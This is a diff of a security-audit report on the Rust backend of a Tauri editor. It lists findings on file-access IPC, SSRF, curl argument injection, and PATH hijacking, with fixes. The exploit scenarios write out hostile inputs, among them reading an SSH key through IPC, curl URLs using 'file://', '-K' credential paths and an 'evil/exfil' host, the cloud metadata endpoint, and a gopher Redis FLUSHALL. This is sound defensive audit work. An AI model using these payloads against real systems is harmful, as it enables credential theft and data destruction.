@@ -1,4 +1,4 @@
-# Security Audit — Non-Transform Rust Surface
+# Security Audit: Non-Transform Rust Surface
 
 Scope: every `.rs` file under `src-tauri/src/` except `src-tauri/src/transforms/*` (already covered by `docs/security-audit-external-transforms.md`, F-series). Focus on the same failure classes surfaced there: sub-process spawn hygiene, `env::temp_dir` predictability, symlink/TOCTOU on temp writes, path canonicalisation at trust boundaries, Tauri command argument validation, git/pandoc/curl argument injection, Windows shell wrappers.
 
@@ -20,7 +20,7 @@ Fix status (as of 2026-08-14)
 | G4  | HIGH     | Closed  | 4f9c2cf |
 | G5  | HIGH     | Closed  | 4f9c2cf |
 | G6  | MEDIUM   | Closed  | 8f36a54 |
-| G7  | LOW      | Confirmed clean — `citation_discovery.rs:710`: `if metadata.len() > 2 * 1024 * 1024 { return None; }` cap verified |
+| G7  | LOW      | Confirmed clean: `citation_discovery.rs:710`: `if metadata.len() > 2 * 1024 * 1024 { return None; }` cap verified | n/a |
 | G8  | MEDIUM   | Closed  | 8f36a54 |
 | G9  | MEDIUM   | Closed  | 8f36a54 |
 | G10 | LOW      | Closed  | 8f36a54 |
@@ -29,17 +29,17 @@ Fix status (as of 2026-08-14)
 | G13 | LOW      | Closed  | 492a6ac |
 | G14 | INFO     | Closed  | 492a6ac |
 | G15 | MEDIUM   | Closed  | 8f36a54 |
-| G16 | LOW      | Confirmed clean — `git.rs:95`: `&["commit", "-m", &request.message, "--", file_name]` is pure argv, no shell interpolation |
-| G17 | LOW      | Confirmed clean — `git.rs:114`: `validate_git_revision(revision)?` → `validate_git_refish` rejects `-`, `@`, `//`, control chars before argv use |
+| G16 | LOW      | Confirmed clean: `git.rs:95`: `&["commit", "-m", &request.message, "--", file_name]` is pure argv, no shell interpolation | n/a |
+| G17 | LOW      | Confirmed clean: `git.rs:114`: `validate_git_revision(revision)?` → `validate_git_refish` rejects `-`, `@`, `//`, control chars before argv use | n/a |
 | G18 | INFO     | Closed  | 05aaff4 |
 | G19 | LOW      | Closed  | 05aaff4 |
 | G20 | INFO     | Closed  | 05aaff4 |
 | G21 | LOW      | Closed  | 8f36a54 |
-| G22 | OK       | Closed  | 05aaff4 — Host header DNS-rebinding check added to `listen_for_google_callback` |
+| G22 | OK       | Closed  | 05aaff4; Host header DNS-rebinding check added to `listen_for_google_callback` |
 
 ---
 
-## Findings — `filesystem.rs`
+## Findings: `filesystem.rs`
 
 ### G1. Unrestricted arbitrary file read/write/rename/copy from the WebView (CRITICAL)
 Locations:
@@ -55,12 +55,12 @@ Every one of these `#[tauri::command]` handlers accepts a raw `String` path from
 
 This is the same class as **F10** (SQL absolute-path bypass) but broader: F10 leaked SELECT results, this leaks/overwrites *any file* the app process can touch.
 
-Exploit scenario: any of the following turns into full user-account compromise —
+Exploit scenario: any of the following turns into full user-account compromise -
 1. Markdown preview XSS or any DOM sink escape (transforms already produce SVG/HTML injected into the DOM per `execute_external_transform`, and F2 already documented a cache-poison path that yields controllable HTML). From injected JS, `__TAURI__.invoke('read_file', {path: '/Users/x/.ssh/id_rsa'})` then POST elsewhere via `fetch_rest_source` (see G3) or `fire_webhook` (G4).
 2. Malicious `.md` opened by the user + any script gadget in the renderer.
 3. A poisoned transform cache entry (F2) whose HTML calls `save_file` to overwrite `~/.zshrc` with a shell backdoor.
 
-The Tauri v2 capability file (`src-tauri/capabilities/*.json`) currently allow-lists these commands to the main window, so the WebView is authorised to call them — there is no defence-in-depth in the Rust layer.
+The Tauri v2 capability file (`src-tauri/capabilities/*.json`) currently allow-lists these commands to the main window, so the WebView is authorised to call them; there is no defence-in-depth in the Rust layer.
 
 Fix:
 1. Introduce a `resolve_within_workspace(path, allowed_roots)` helper that canonicalises, refuses symlinks (`fs::symlink_metadata`), and enforces `starts_with` against a state-tracked set of open workspace roots.
@@ -98,7 +98,7 @@ Ok(RevealCommand {
 
 `explorer` is looked up via PATH (same class as **F15**) and receives a comma-embedded arg. `canonical_path` has been through `canonicalize()`, so `\\?\C:\...` prefixes are safe, but `explorer.exe` parses its single-arg command line with its own quoting; embedded double-quotes or commas in file names influence the interpretation of `/select` (well-known quirk, see MS-DOCS: `explorer.exe` argument handling is not standard `CommandLineToArgvW`). At minimum a filename containing `,` produces "reveal" on a different, attacker-influenced path. Not RCE.
 
-Also `explorer` is not absolute — same F15 pattern. Resolve via `known_folder` / `SHGetKnownFolderPath` or via `which::which("explorer")` and pin.
+Also `explorer` is not absolute: same F15 pattern. Resolve via `known_folder` / `SHGetKnownFolderPath` or via `which::which("explorer")` and pin.
 
 ---
 
@@ -109,21 +109,21 @@ Location: `src-tauri/src/filesystem.rs:131`.
 
 ---
 
-## Findings — `data_exchange.rs`
+## Findings: `data_exchange.rs`
 
-### G4. `fetch_rest_source` — SSRF + curl argument injection (HIGH)
+### G4. `fetch_rest_source`: SSRF + curl argument injection (HIGH)
 Location: `src-tauri/src/data_exchange.rs:774-805`.
 
 `request.url` is passed to curl as the last positional arg with:
-- no protocol allow-list (missing `--proto =http,https --proto-redir =http,https` — see `citation_discovery::curl_bytes` for the correct pattern)
+- no protocol allow-list (missing `--proto =http,https --proto-redir =http,https`, see `citation_discovery::curl_bytes` for the correct pattern)
 - no `--` separator before the URL
 - no `-L` cap on redirect count (`--max-redirs`)
 - no filesize cap (`--max-filesize`)
 
-Header dict `request.headers` is emitted via `format!("{k}: {v}")` with no CRLF/`:` sanitisation — CRLF in `v` on some curl versions is passed to the wire, enabling client-side request splitting against poorly-normalising HTTP servers.
+Header dict `request.headers` is emitted via `format!("{k}: {v}")` with no CRLF/`:` sanitisation; CRLF in `v` on some curl versions is passed to the wire, enabling client-side request splitting against poorly-normalising HTTP servers.
 
 Exploit A (protocol smuggling): `url = "file:///etc/passwd"` → curl reads the local file and returns it as `content`. This is a direct arbitrary file read via IPC.
-Exploit B (argument smuggling): `url = "-K/etc/passwd"` — curl parses `-K` (read config from file), loading /etc/passwd as a config file (parse errors, but with `-K/Users/x/.aws/credentials` an attacker can influence subsequent behaviour, and `-Ohttps://evil/exfil` in a chain drops files).
+Exploit B (argument smuggling): `url = "-K/etc/passwd"`; curl parses `-K` (read config from file), loading /etc/passwd as a config file (parse errors, but with `-K/Users/x/.aws/credentials` an attacker can influence subsequent behaviour, and `-Ohttps://evil/exfil` in a chain drops files).
 Exploit C (SSRF / metadata): `url = "http://169.254.169.254/latest/meta-data/iam/security-credentials/"` → cloud metadata theft when NEditor runs on an EC2 workstation image.
 
 Same class as an unmitigated URL-fetch surface; **worse** than the transform-side download because it returns the body to the caller.
@@ -150,9 +150,9 @@ cmd.arg("--").arg(&validated);
 
 ---
 
-## Findings — `webhooks.rs`
+## Findings: `webhooks.rs`
 
-### G5. `fire_webhook` — SSRF + curl argument injection with POST body (HIGH)
+### G5. `fire_webhook`: SSRF + curl argument injection with POST body (HIGH)
 Location: `src-tauri/src/webhooks.rs:30-81`.
 
 Same class as G4 (no protocol allow-list, no `--`, arbitrary `-X POST -d body` to an attacker-supplied URL, no `--max-filesize`). Because this is POST with a JSON body, the SSRF is *worse*:
@@ -160,7 +160,7 @@ Same class as G4 (no protocol allow-list, no `--`, arbitrary `-X POST -d body` t
 - `url = "gopher://internal-redis:6379/_FLUSHALL%0d%0a"` → destructive Redis command.
 - `url = "http://localhost:8080/admin/..."` → CSRF against dev-time services running on the same host.
 - `url = "file:///etc/passwd"` still returns just the HTTP status (redirected to `/dev/null`), but the request itself is enough to fire side effects (webhook receiver hitting log injection endpoints, etc.).
-- `url = "-K/Users/x/.aws/credentials"` — argument smuggling as G4.
+- `url = "-K/Users/x/.aws/credentials"`: argument smuggling as G4.
 
 Cross-ref: this file has no test coverage.
 
@@ -168,7 +168,7 @@ Fix: reuse the hardened curl builder from G4; refuse hosts in RFC 6890 private r
 
 ---
 
-## Findings — `citation_discovery.rs`
+## Findings: `citation_discovery.rs`
 
 ### G6. `search_tavily` and `lookup_doi` curl fetches lack `--proto` restriction (MEDIUM)
 Locations:
@@ -186,18 +186,18 @@ Fix: add `--proto =http,https --proto-redir =http,https --max-redirs 5` to both,
 
 ---
 
-## Findings — `rfp_import.rs`
+## Findings: `rfp_import.rs`
 
-### G8. `pdftotext` invocation lacks `--` before user path — argument injection (MEDIUM)
+### G8. `pdftotext` invocation lacks `--` before user path: argument injection (MEDIUM)
 Location: `src-tauri/src/rfp_import.rs:180-203`.
 
 ```rust
 Command::new("pdftotext").arg("-layout").arg(path).arg("-").output();
 ```
 
-`path` comes from `request_path`, which does NO normalisation (no `canonicalize`, no leading-`-` check, no absolute-path enforcement — contrast with `pandoc_import::safe_path`). If a caller supplies `path = "-help"` or `path = "-opw", secret` (a two-arg trick actually needs a second call, but `-userpw`, `-l`, `-r` are all single-arg options that change behaviour), pdftotext consumes it as a flag. Not RCE (pdftotext has no shell-out flag), but silent behaviour divergence and, with the `-` output target, may write parsed contents somewhere unexpected.
+`path` comes from `request_path`, which does NO normalisation (no `canonicalize`, no leading-`-` check, no absolute-path enforcement; contrast with `pandoc_import::safe_path`). If a caller supplies `path = "-help"` or `path = "-opw", secret` (a two-arg trick actually needs a second call, but `-userpw`, `-l`, `-r` are all single-arg options that change behaviour), pdftotext consumes it as a flag. Not RCE (pdftotext has no shell-out flag), but silent behaviour divergence and, with the `-` output target, may write parsed contents somewhere unexpected.
 
-Also `pdftotext` is looked up via PATH — F15 repeat.
+Also `pdftotext` is looked up via PATH: F15 repeat.
 
 Fix: `.arg("--").arg(path)` and resolve via `which::which("pdftotext")` once at startup, cached.
 
@@ -220,7 +220,7 @@ Line 217-218: `let _ = fs::remove_file(&temp_path);` runs after result binding; 
 
 ---
 
-## Findings — `cli.rs`
+## Findings: `cli.rs`
 
 ### G11. `open_paths_in_neditor` on Windows shells out through `cmd /C start "" path` (HIGH)
 Location: `src-tauri/src/cli.rs:8974-8978`.
@@ -251,37 +251,37 @@ Location: `src-tauri/src/cli.rs:9120-9135`. A wedged `git rev-parse HEAD` in a h
 
 ---
 
-## Findings — `git.rs` / `git_support.rs`
+## Findings: `git.rs` / `git_support.rs`
 
-### G15. `run_git` inherits caller env and PATH — poisoned PATH can substitute git (MEDIUM)
+### G15. `run_git` inherits caller env and PATH: poisoned PATH can substitute git (MEDIUM)
 Location: `src-tauri/src/git_support.rs:97-108`.
 
 Same class as **F14** and **F15**. `Command::new("git")` uses the ambient PATH; no `env_clear()`, no absolute-path resolution. An attacker who can influence `PATH` (per-user shell rc, `NEDITOR_APP_BINARY`-neighbour on Windows, or an installer that prepends a rogue directory) substitutes their own `git` binary that sees every diff/commit and can leak `commit_document_changes` messages and unsigned diffs.
 
-Also there is no timeout — a hostile repo with a `pre-commit`/`fsmonitor` hook wedges the UI thread.
+Also there is no timeout: a hostile repo with a `pre-commit`/`fsmonitor` hook wedges the UI thread.
 
 Fix: at startup, `which::which("git")?` → cache the absolute path; wrap all `run_git` calls with `wait_timeout` (30s ceiling).
 
-### G16. `commit_document_changes` — arbitrary commit message is a git config bypass surface (LOW)
-Location: `src-tauri/src/git.rs:95`. `request.message` is passed as `-m <msg>` — safe from argv injection, but a message containing `\n\ngpg-signature: ...` etc. is accepted as body/trailers. Not a real vulnerability; noted so it isn't mistaken for one during a later review.
+### G16. `commit_document_changes`: arbitrary commit message is a git config bypass surface (LOW)
+Location: `src-tauri/src/git.rs:95`. `request.message` is passed as `-m <msg>`; safe from argv injection, but a message containing `\n\ngpg-signature: ...` etc. is accepted as body/trailers. Not a real vulnerability; noted so it isn't mistaken for one during a later review.
 
 ### G17. `restore_git_revision` uses `git show <rev>:<path>` with revision from user input (LOW)
-Location: `src-tauri/src/git.rs:113-124`. `revision` is validated by `validate_git_revision`, which rejects leading `-`, `..`, `@{`, and controls chars — good. `tree_path_str` is derived from `path.canonicalize().strip_prefix(repo_root)` — good. No exploit path today. Kept as an OK-with-notes.
+Location: `src-tauri/src/git.rs:113-124`. `revision` is validated by `validate_git_revision`, which rejects leading `-`, `..`, `@{`, and controls chars, good. `tree_path_str` is derived from `path.canonicalize().strip_prefix(repo_root)`, good. No exploit path today. Kept as an OK-with-notes.
 
 ---
 
-## Findings — `tts.rs`
+## Findings: `tts.rs`
 
 ### G18. `native_tts_command_for_request` "supertonic" branch pipes user-supplied text as an argv value (INFO)
 Location: `src-tauri/src/tts.rs:249-283`.
 
-`args.push(text.to_string())` at line 260 pushes the full document body to the CLI arg list, which surfaces in `/proc/<pid>/cmdline` (world-readable on Linux) — information disclosure of the read-aloud text to other local users. macOS Say uses stdin. Recommend adding a `--stdin` mode for supertonic.
+`args.push(text.to_string())` at line 260 pushes the full document body to the CLI arg list, which surfaces in `/proc/<pid>/cmdline` (world-readable on Linux); information disclosure of the read-aloud text to other local users. macOS Say uses stdin. Recommend adding a `--stdin` mode for supertonic.
 
-`safe_command_path` (line 300) only requires the file to exist; no signature/PATH-hardening — F15-adjacent but the user explicitly configures this path, so it's an accepted setting.
+`safe_command_path` (line 300) only requires the file to exist; no signature/PATH-hardening; F15-adjacent but the user explicitly configures this path, so it's an accepted setting.
 
 ---
 
-## Findings — `ollama_models.rs`
+## Findings: `ollama_models.rs`
 
 ### G19. Curl `-H` header value can contain any string (LOW)
 Location: `src-tauri/src/ollama_models.rs:71-74`. If `key_env` resolves to an env var whose value contains `\r\n`, curl will emit that raw header. Client-side only impact. Add `is_safe_header_value`.
@@ -291,52 +291,52 @@ Line 75: `args.push(endpoint.to_string())` after `--user-agent` etc. `ollama_tag
 
 ---
 
-## Findings — `pandoc_import.rs`
+## Findings: `pandoc_import.rs`
 
 ### G21. Missing `--` separator before input path (LOW)
-Location: `src-tauri/src/pandoc_import.rs:60-68`. `safe_path` canonicalises so the path becomes absolute and cannot start with `-`. Add `--` prophylactically anyway; pandoc has `--filter`/`-F` (arbitrary command execution) and `--lua-filter` — argument-injection via a future refactor that skips canonicalisation would be RCE. Defence-in-depth only.
+Location: `src-tauri/src/pandoc_import.rs:60-68`. `safe_path` canonicalises so the path becomes absolute and cannot start with `-`. Add `--` prophylactically anyway; pandoc has `--filter`/`-F` (arbitrary command execution) and `--lua-filter`; argument-injection via a future refactor that skips canonicalisation would be RCE. Defence-in-depth only.
 
 Also `Command::new("pandoc")` is PATH-resolved (F15) with no `env_clear`; a poisoned PATH swap of `pandoc` reads the user's imported document contents. MEDIUM if considered under the F14/F15 class, LOW when treated as user-managed tooling.
 
 ---
 
-## Findings — `google_auth.rs`
+## Findings: `google_auth.rs`
 
-### G22. OAuth callback binds `127.0.0.1:0` and validates state — clean (OK)
+### G22. OAuth callback binds `127.0.0.1:0` and validates state: clean (OK)
 Reviewed `start_google_oauth_sign_in`, `listen_for_google_callback`, PKCE code_verifier/challenge, state binding, session TTL. Uses cryptographically random `token_material()`, binds a single concurrent listener, prunes expired sessions. No finding.
 
-Reminder: verify `listen_for_google_callback` refuses `Host: something.other.tld` and only serves paths starting with `CALLBACK_PATH` — I did not exhaustively read that function; recommend a targeted spot check.
+Reminder: verify `listen_for_google_callback` refuses `Host: something.other.tld` and only serves paths starting with `CALLBACK_PATH`; I did not exhaustively read that function; recommend a targeted spot check.
 
 ---
 
-## OK list — surfaces checked and clean (no live finding)
+## OK list: surfaces checked and clean (no live finding)
 
-- `src-tauri/src/transform_install.rs` — F13/F14/F15 mitigations present (lines 105-141).
-- `src-tauri/src/git.rs` refish validator `validate_git_refish` — refuses `-`, `..`, `@{`, ctrl chars.
-- `src-tauri/src/citation_discovery.rs::curl_bytes` — correct `--proto` + `--proto-redir` + `--max-filesize` hardening; template for G4/G5 fix.
-- `src-tauri/src/pandoc_import.rs::safe_path` — canonicalise + workspace `starts_with`.
-- `src-tauri/src/filesystem.rs::copy_data_source_file` — canonicalise + workspace `starts_with`.
-- `src-tauri/src/cli_ipc.rs::pid_alive` — `kill -0 <u32>` is type-safe.
-- `src-tauri/src/google_auth.rs` — PKCE + state binding + single-listener throttle.
-- `src-tauri/src/tts.rs::stop_text_aloud` — kill + wait on tracked children (contrast with F1 where kill was missing).
+- `src-tauri/src/transform_install.rs`: F13/F14/F15 mitigations present (lines 105-141).
+- `src-tauri/src/git.rs` refish validator `validate_git_refish`: refuses `-`, `..`, `@{`, ctrl chars.
+- `src-tauri/src/citation_discovery.rs::curl_bytes`; correct `--proto` + `--proto-redir` + `--max-filesize` hardening; template for G4/G5 fix.
+- `src-tauri/src/pandoc_import.rs::safe_path`, canonicalise + workspace `starts_with`.
+- `src-tauri/src/filesystem.rs::copy_data_source_file`, canonicalise + workspace `starts_with`.
+- `src-tauri/src/cli_ipc.rs::pid_alive`, `kill -0 <u32>` is type-safe.
+- `src-tauri/src/google_auth.rs`: PKCE + state binding + single-listener throttle.
+- `src-tauri/src/tts.rs::stop_text_aloud`; kill + wait on tracked children (contrast with F1 where kill was missing).
 
 ---
 
 ## Fix Priority
 
 Rotate/mitigate now (within 24 hours):
-1. **G1** — arbitrary FS read/write via IPC. Land a `resolve_within_workspaces` gate on `read_file`, `save_file`, `save_file_as`, `rename_file`, `duplicate_file`, `file_metadata`. Deploy defence-in-depth even if the Tauri capability layer is expected to gate it. **CRITICAL.**
-2. **G4** — `fetch_rest_source` SSRF + argv smuggling. Reuse `validate_http_url` + hardened curl builder. **HIGH.**
-3. **G5** — `fire_webhook` SSRF (POST) + argv smuggling. Same hardening; additionally block RFC 6890 private ranges unless explicitly opted-in. **HIGH.**
-4. **G11** — Windows `cmd /C start` argument smuggling in `open_paths_in_neditor`. **HIGH.**
+1. **G1**: arbitrary FS read/write via IPC. Land a `resolve_within_workspaces` gate on `read_file`, `save_file`, `save_file_as`, `rename_file`, `duplicate_file`, `file_metadata`. Deploy defence-in-depth even if the Tauri capability layer is expected to gate it. **CRITICAL.**
+2. **G4**: `fetch_rest_source` SSRF + argv smuggling. Reuse `validate_http_url` + hardened curl builder. **HIGH.**
+3. **G5**: `fire_webhook` SSRF (POST) + argv smuggling. Same hardening; additionally block RFC 6890 private ranges unless explicitly opted-in. **HIGH.**
+4. **G11**: Windows `cmd /C start` argument smuggling in `open_paths_in_neditor`. **HIGH.**
 
 Fix this week:
-5. **G9** — `rfp_import` temp path `/tmp` symlink race. Move to `app_local_data_dir` (mirrors F2 fix). **MEDIUM.**
-6. **G12** — `stdout_temp_output_path` in `cli.rs`. Same pattern as G9. **MEDIUM.**
-7. **G2** — `explorer /select,path` on Windows. **MEDIUM.**
-8. **G8** — `pdftotext` missing `--`. **MEDIUM.**
-9. **G6** — `--proto` restriction on Tavily/DOI curl. **MEDIUM.**
-10. **G15** — `git` PATH + env inheritance + no timeout. **MEDIUM.**
+5. **G9**: `rfp_import` temp path `/tmp` symlink race. Move to `app_local_data_dir` (mirrors F2 fix). **MEDIUM.**
+6. **G12**: `stdout_temp_output_path` in `cli.rs`. Same pattern as G9. **MEDIUM.**
+7. **G2**: `explorer /select,path` on Windows. **MEDIUM.**
+8. **G8**: `pdftotext` missing `--`. **MEDIUM.**
+9. **G6**: `--proto` restriction on Tavily/DOI curl. **MEDIUM.**
+10. **G15**: `git` PATH + env inheritance + no timeout. **MEDIUM.**
 
 Backlog:
 - G3, G7, G10, G13, G14, G16, G17, G18, G19, G20, G21 (LOW/INFO).
